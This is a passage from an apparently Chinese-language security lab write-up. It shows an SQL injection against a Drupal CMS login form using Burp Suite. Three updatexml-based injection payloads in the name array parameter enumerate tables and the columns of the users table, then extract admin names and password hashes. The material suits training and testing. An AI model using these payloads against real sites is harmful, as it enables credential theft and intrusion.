-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">&amp;name[0 or updatexml(0,concat(0xa,(SELECT table_name FROM information_schema.tables WHERE  table_schema like database()limit 70,1)),0)%23]=bob&amp;name[0]=a
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-e4fa0deeeecd.webp">
-        <img src="/images/security/sec-e4fa0deeeecd.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 17"
-             
-             loading="lazy" decoding="async" width="844" height="957"/>
-    </a>
-</div>
-</p>
-<p>在右侧【Response】找到第73行代码，构造POC后爆出drupal数据库中用于存储登录用户的数据表。修改数据包内容，将pass字段后面的内容替换为所构造的POC内容并重新发送请求。通过借助MySQL自带的information_schema数据库查询目标服务drupal数据库下的数据表信息。可以发现当前drupal数据库中存在一个用于登录用户的users数据表。如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-a37ec1db786b.webp">
-        <img src="/images/security/sec-a37ec1db786b.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 18"
-             
-             loading="lazy" decoding="async" width="1440" height="770"/>
-    </a>
-</div>
-</p>
-<p>在左侧的第15行代码的【Log+in】结尾处修改POC为以下语句,并单击【Send】按钮，如下图所示。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">&amp;name[0 or updatexml(0,concat(0xa,(SELECT group_concat(column_name) FROM information_schema.columns WHERE  table_schema like database()and table_name like&#39;users&#39;)),0)%23]=bob&amp;name[0]=a
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-e82a7d6d708a.webp">
-        <img src="/images/security/sec-e82a7d6d708a.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 19"
-             
-             loading="lazy" decoding="async" width="847" height="931"/>
-    </a>
-</div>
-</p>
-<p>在右侧【Response】找到第73行代码，构造POC后爆出users数据表中存在的字段名称。修改数据包内容，将pass字段后面的内容替换为所构造的POC内容并重新发送请求。如下图所示，可以发现当前users数据表中存在的字段名称分别为uid、name、pass、mail、theme、signat。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-d18a65a73395.webp">
-        <img src="/images/security/sec-d18a65a73395.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 20"
-             
-             loading="lazy" decoding="async" width="1440" height="774"/>
-    </a>
-</div>
-</p>
-<p>在左侧的第15行代码的【Log+in】结尾处修改POC为以下语句,并单击【Send】按钮，如下图所示。</p>
-<div class="highlight"><div class="chroma">
-<table class="lntable"><tr><td class="lntd">
-<pre tabindex="0" class="chroma"><code><span class="lnt">1
-</span></code></pre></td>
-<td class="lntd">
-<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">&amp;name[0 or updatexml(0,concat(0xa,substring((SELECT group_concat(name,&#39; &#39;,pass) FROM users),1,60)),0)%23]=bob&amp;name[0]=a
-</span></span></code></pre></td></tr></table>
-</div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-7abe04d7c84d.webp">
-        <img src="/images/security/sec-7abe04d7c84d.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 21"
-             
-             loading="lazy" decoding="async" width="843" height="976"/>
-    </a>
-</div>
-</p>
-<p>在右侧【Response】找到第73行代码，构造POC后爆出users数据表中所有字段数据信息。根据上一步骤查询出的字段，选择用处比较大的字段（name、pass）进行查看，将pass字段后面的内容替换为POC内容，查询出usres表中相关字段的值。可以发现当前users数据表中存在一个名为admin的用户。如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-d073fd6ba8e2.webp">
-        <img src="/images/security/sec-d073fd6ba8e2.webp"
-             alt="对目标服务器的 Drupal CMS 漏洞进行利用：3.构造恶意请求数据包，获取目标网站数据库相关信息 配图 22"
-             
-             loading="lazy" decoding="async" width="1440" height="767"/>
-    </a>
-</div>
-</p>
-<h2 id="实验结论">【实验结论】</h2><p>通过上述实验操作，能够利用Burp Suite工具抓取并构造恶意请求数据包对目标网站进行SQL注入漏洞利用，获取到目标网站管理员名称以及口令信息，满足实验预期要求。</p>
 ]]></content:encoded>
     </item>
   </channel>
